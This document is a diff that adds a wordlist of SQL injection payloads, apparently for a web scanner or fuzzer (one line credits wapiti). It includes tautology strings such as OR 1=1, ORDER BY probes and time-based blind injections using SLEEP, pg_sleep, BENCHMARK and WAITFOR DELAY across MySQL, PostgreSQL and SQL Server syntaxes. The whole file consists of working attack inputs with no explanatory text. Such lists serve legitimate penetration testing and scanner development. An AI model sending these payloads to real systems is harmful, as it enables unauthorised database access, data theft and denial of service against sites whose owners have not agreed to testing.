@@ -1,0 +1,100 @@
+'
+OR 1=1
+# from wapiti
+ORDER BY SLEEP(5)
+"
+''
+1 or sleep(__TIME__)#
+" or sleep(__TIME__)#
+benchmark(10000000,MD5(1))#
+;
+)
+";waitfor delay '0:0:__TIME__'--
+1) or pg_sleep(__TIME__)--
+/
+1) or sleep(__TIME__)#
+//
+") or sleep(__TIME__)="
+1)) or sleep(__TIME__)#
+")) or sleep(__TIME__)="
+pg_sleep(__TIME__)--
+;waitfor delay '0:0:__TIME__'--
+);waitfor delay '0:0:__TIME__'--
+");waitfor delay '0:0:__TIME__'--
+));waitfor delay '0:0:__TIME__'--
+"));waitfor delay '0:0:__TIME__'--
+1)) or benchmark(10000000,MD5(1))#
+1 or benchmark(10000000,MD5(1))#
+" or benchmark(10000000,MD5(1))#
+1) or benchmark(10000000,MD5(1))#
+") or benchmark(10000000,MD5(1))#
+ORDER BY SLEEP(5)#
+")) or benchmark(10000000,MD5(1))#
+1 or pg_sleep(__TIME__)--
+" or pg_sleep(__TIME__)--
+") or pg_sleep(__TIME__)--
+ORDER BY SLEEP(5)--
+1)) or pg_sleep(__TIME__)--
+")) or pg_sleep(__TIME__)--
+)%20or%20('x'='x
+waitfor delay '0:0:20' /*
+and 0=benchmark(3000000,MD5(1))%20/*
+SLEEP(1) /*‘ or SLEEP(1) or ‘“ or SLEEP(1) or “*/
+AND (SELECT * FROM (SELECT(SLEEP(5)))bAKL) AND 'vRxe'='vRxe
+OR 1=0
+%20or%201=1
+sleep(__TIME__)#
+ORDER BY 1,SLEEP(5)
+waitfor delay '0:0:20' --
+and 0=benchmark(3000000,MD5(1))%20--
+SLEEP(1) /*' or SLEEP(1) or '" or SLEEP(1) or "*/
+AND (SELECT * FROM (SELECT(SLEEP(5)))YjoC) AND '%'='
+`
+OR x=x
+' waitfor delay '0:0:20' /*
+and 0=benchmark(3000000,MD5(1))%20%23
+AND (SELECT * FROM (SELECT(SLEEP(5)))nQIP)
+; execute immediate 'sel' || 'ect us' || 'er'
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A'))
+IF(SUBSTR(@@version,1,1)<5,BENCHMARK(2000000,SHA1(0xDE7EC71F1)),SLEEP(1))/*'XOR(IF(SUBSTR(@@version,1,1)<5,BENCHMARK(2000000,SHA1(0xDE7EC71F1)),SLEEP(1)))OR'|"XOR(IF(SUBSTR(@@version,1,1)<5,BENCHMARK(2000000,SHA1(0xDE7EC71F1)),​SLEEP(1)))OR"*/
+'"
+``
+OR x=y
+' waitfor delay '0:0:20' --
+' and 0=benchmark(3000000,MD5(1))%20/*
+AND (SELECT * FROM (SELECT(SLEEP(5)))nQIP)--
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4
+,
+update
+OR 1=1#
+' or sleep(__TIME__)#
+" waitfor delay '0:0:20' /*
+' and 0=benchmark(3000000,MD5(1))%20--
+AND (SELECT * FROM (SELECT(SLEEP(5)))nQIP)#
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5
+OR 1=0#
+SLEEP(5)#
+" or sleep(__TIME__)="
+" waitfor delay '0:0:20' --
+' and 0=benchmark(3000000,MD5(1))%20%23
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6
+""
+')
+OR x=x#
+SLEEP(5)--
+' or sleep(__TIME__)='
+) waitfor delay '0:0:20' /*
+" and 0=benchmark(3000000,MD5(1))%20/*
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7
+")
+OR x=y#
+SLEEP(5)="
+) waitfor delay '0:0:20' --
+" and 0=benchmark(3000000,MD5(1))%20--
+||(elt(-3+5,bin(15),ord(10),hex(char(45))))
+ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8
+");
+OR 1=1--
+SLEEP(5)='
+"hi"") or (""a""=""a"
+)) waitfor delay '0:0:20' /*
